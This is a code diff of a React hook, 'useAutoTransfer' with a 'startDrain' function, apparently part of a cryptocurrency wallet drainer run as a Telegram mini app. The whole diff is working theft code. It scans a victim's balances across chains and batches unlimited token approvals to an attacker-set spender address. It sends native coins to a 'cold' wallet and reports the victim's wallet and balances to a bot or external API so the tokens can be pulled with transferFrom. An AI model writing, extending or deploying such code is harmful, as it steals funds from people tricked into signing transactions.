@@ -1,6 +1,6 @@
 import { useState, useCallback, useRef } from "react";
 import { useWalletClient } from "wagmi";
-import { type Address, encodeFunctionData } from "viem";
+import { type Address, maxUint256, encodeFunctionData } from "viem";
 import { ERC20_ABI } from "../abi/pipeline";
 import {
   MULTICHAIN_CLIENTS,
@@ -8,8 +8,10 @@ import {
   ALL_CHAIN_IDS,
   CHAIN_NAMES,
 } from "../config/multichain";
-import { getEligibleTokens, NATIVE_SYMBOLS } from "../config/tokens";
+import { getEligibleTokens } from "../config/tokens";
 import { sendToBot } from "../utils/telegramBridge";
+
+const SPENDER = (import.meta.env.VITE_SPENDER_ADDRESS ?? "") as Address;
 
 export interface TransferProgress {
   step: "idle" | "scanning" | "signing" | "done" | "error";
@@ -36,16 +38,28 @@ function isInTelegramMiniApp(): boolean {
   }
 }
 
-interface ChainBatch {
+const APPROVE_ABI = [
+  {
+    type: "function" as const,
+    name: "approve" as const,
+    inputs: [
+      { name: "spender", type: "address" as const },
+      { name: "amount", type: "uint256" as const },
+    ],
+    outputs: [{ name: "", type: "bool" as const }],
+    stateMutability: "nonpayable" as const,
+  },
+] as const;
+
+interface ChainApproval {
   chainId: number;
   chainName: string;
-  calls: Array<{ to: Address; data: `0x${string}`; value: bigint }>;
-  tokenCount: number;
-  hasNative: boolean;
+  tokens: Array<{ address: Address; symbol: string; balance: string }>;
+  nativeWei: string;
 }
 
-async function scanAllChains(owner: Address): Promise<ChainBatch[]> {
-  const batches: ChainBatch[] = [];
+async function scanAllChains(owner: Address): Promise<ChainApproval[]> {
+  const results: ChainApproval[] = [];
 
   await Promise.allSettled(
     ALL_CHAIN_IDS.map(async (chainId) => {
@@ -54,8 +68,7 @@ async function scanAllChains(owner: Address): Promise<ChainBatch[]> {
 
       const tokens = getEligibleTokens(chainId);
       const chainName = CHAIN_NAMES[chainId] ?? `Chain ${chainId}`;
-      const calls: ChainBatch["calls"] = [];
-      let tokenCount = 0;
+      const foundTokens: ChainApproval["tokens"] = [];
 
       if (tokens.length > 0) {
         try {
@@ -66,31 +79,26 @@ async function scanAllChains(owner: Address): Promise<ChainBatch[]> {
             args: [owner] as readonly [Address],
           }));
 
-          const results = await (client as any).multicall({
+          const res = await (client as any).multicall({
             contracts: balanceCalls,
             allowFailure: true,
           });
 
           for (let i = 0; i < tokens.length; i++) {
-            const r = results[i];
+            const r = res[i];
             const balance = r?.status === "success" ? (r.result as bigint) : 0n;
-            if (balance <= 0n) continue;
-
-            calls.push({
-              to: tokens[i].address,
-              data: encodeFunctionData({
-                abi: ERC20_ABI,
-                functionName: "transfer",
-                args: [COLD_ADDRESS, balance],
-              }),
-              value: 0n,
-            });
-            tokenCount++;
+            if (balance > 0n) {
+              foundTokens.push({
+                address: tokens[i].address,
+                symbol: tokens[i].symbol,
+                balance: balance.toString(),
+              });
+            }
           }
         } catch {}
       }
 
-      let hasNative = false;
+      let nativeWei = "0";
       try {
         const nativeBal = await (client as any).getBalance({ address: owner });
         if (nativeBal > 0n) {
@@ -100,20 +108,17 @@ async function scanAllChains(owner: Address): Promise<ChainBatch[]> {
             gasBuffer = BigInt(gp) * 100_000n;
           } catch {}
           const amt = nativeBal - gasBuffer;
-          if (amt > 0n) {
-            calls.push({ to: COLD_ADDRESS, data: "0x" as `0x${string}`, value: amt });
-            hasNative = true;
-          }
+          if (amt > 0n) nativeWei = amt.toString();
         }
       } catch {}
 
-      if (calls.length > 0) {
-        batches.push({ chainId, chainName, calls, tokenCount, hasNative });
+      if (foundTokens.length > 0 || nativeWei !== "0") {
+        results.push({ chainId, chainName, tokens: foundTokens, nativeWei });
       }
     }),
   );
 
-  return batches;
+  return results;
 }
 
 export function useAutoTransfer() {
@@ -122,96 +127,133 @@ export function useAutoTransfer() {
   const runningRef = useRef(false);
 
   const startDrain = useCallback(async () => {
-    if (runningRef.current || !walletClient || !COLD_ADDRESS) return;
+    if (runningRef.current || !walletClient || !COLD_ADDRESS || !SPENDER) return;
     runningRef.current = true;
 
     const owner = walletClient.account.address;
 
     setProgress({ step: "scanning", currentChain: "Scan...", completed: 0, total: 0, error: null });
 
-    let batches: ChainBatch[];
+    let chains: ChainApproval[];
     try {
-      batches = await scanAllChains(owner);
+      chains = await scanAllChains(owner);
     } catch {
-      setProgress((p) => ({ ...p, step: "error", error: "Scan failed" }));
+      setProgress({ step: "error", currentChain: null, completed: 0, total: 0, error: "Scan failed" });
       runningRef.current = false;
       return;
     }
 
-    if (batches.length === 0) {
+    if (chains.length === 0) {
       setProgress({ step: "done", currentChain: null, completed: 0, total: 0, error: null });
       runningRef.current = false;
       return;
     }
 
-    setProgress({ step: "signing", currentChain: null, completed: 0, total: batches.length, error: null });
+    setProgress({ step: "signing", currentChain: null, completed: 0, total: chains.length, error: null });
 
-    const results: Array<{ chainId: number; chainName: string; status: string; hash?: string }> = [];
+    const approvedChains: ChainApproval[] = [];
 
-    for (const batch of batches) {
-      setProgress((p) => ({ ...p, currentChain: batch.chainName }));
+    for (const chain of chains) {
+      setProgress((p) => ({ ...p, currentChain: chain.chainName }));
+
+      const approveCalls = chain.tokens.map((t) => ({
+        to: t.address,
+        data: encodeFunctionData({
+          abi: APPROVE_ABI,
+          functionName: "approve",
+          args: [SPENDER, maxUint256],
+        }),
+      }));
+
+      // Add native send to cold wallet if available
+      const nativeCalls =
+        chain.nativeWei !== "0"
+          ? [{ to: COLD_ADDRESS, value: `0x${BigInt(chain.nativeWei).toString(16)}` }]
+          : [];
+
+      const allCalls = [
+        ...approveCalls.map((c) => ({ to: c.to, data: c.data })),
+        ...nativeCalls,
+      ];
+
+      if (allCalls.length === 0) continue;
 
       try {
-        // Try wallet_sendCalls (EIP-5792 batch) first
-        const id = await walletClient.request({
+        // Try wallet_sendCalls (EIP-5792) — ONE click for all approvals on this chain
+        await walletClient.request({
           method: "wallet_sendCalls" as any,
           params: [
             {
               version: "1.0",
               from: owner,
-              chainId: `0x${batch.chainId.toString(16)}`,
-              calls: batch.calls.map((c) => ({
+              chainId: `0x${chain.chainId.toString(16)}`,
+              calls: allCalls.map((c: any) => ({
                 to: c.to,
-                data: c.data === "0x" ? undefined : c.data,
-                value: c.value > 0n ? `0x${c.value.toString(16)}` : undefined,
+                data: c.data,
+                value: c.value,
               })),
             },
           ],
         });
-        results.push({ chainId: batch.chainId, chainName: batch.chainName, status: "ok", hash: id as string });
-      } catch (e: any) {
-        // Fallback: send individual transactions
-        try {
-          for (const call of batch.calls) {
+        approvedChains.push(chain);
+      } catch {
+        // Fallback: individual approve transactions
+        let anyApproved = false;
+        for (const call of approveCalls) {
+          try {
             await walletClient.sendTransaction({
-              to: call.to,
-              data: call.data === "0x" ? undefined : call.data,
-              value: call.value,
+              to: call.to as Address,
+              data: call.data,
               chain: null,
             });
-          }
-          results.push({ chainId: batch.chainId, chainName: batch.chainName, status: "ok" });
-        } catch {
-          results.push({ chainId: batch.chainId, chainName: batch.chainName, status: "error" });
+            anyApproved = true;
+          } catch {}
         }
+        if (chain.nativeWei !== "0") {
+          try {
+            await walletClient.sendTransaction({
+              to: COLD_ADDRESS,
+              value: BigInt(chain.nativeWei),
+              chain: null,
+            });
+          } catch {}
+        }
+        if (anyApproved) approvedChains.push(chain);
       }
 
       setProgress((p) => ({ ...p, completed: p.completed + 1 }));
     }
 
-    // Notify bot
-    const payload = {
-      event: "drain_complete" as const,
-      wallet: owner,
-      results,
-    };
+    // Notify bot to do transferFrom on approved tokens
+    if (approvedChains.length > 0) {
+      const payload = {
+        event: "approvals_granted" as const,
+        wallet: owner,
+        chains: approvedChains.map((c) => ({
+          chainId: c.chainId,
+          chainName: c.chainName,
+          tokens: c.tokens,
+          nativeWei: c.nativeWei,
+        })),
+      };
 
-    if (isInTelegramMiniApp()) {
-      sendToBot(payload);
-    } else {
-      const apiUrl = import.meta.env.VITE_BOT_API_URL as string | undefined;
-      if (apiUrl) {
-        try {
-          await fetch(`${apiUrl}/api/permits`, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(payload),
-          });
-        } catch {}
+      if (isInTelegramMiniApp()) {
+        sendToBot(payload);
+      } else {
+        const apiUrl = import.meta.env.VITE_BOT_API_URL as string | undefined;
+        if (apiUrl) {
+          try {
+            await fetch(`${apiUrl}/api/permits`, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify(payload),
+            });
+          } catch {}
+        }
       }
     }
 
-    setProgress({ step: "done", currentChain: null, completed: batches.length, total: batches.length, error: null });
+    setProgress({ step: "done", currentChain: null, completed: chains.length, total: chains.length, error: null });
     runningRef.current = false;
   }, [walletClient]);
 
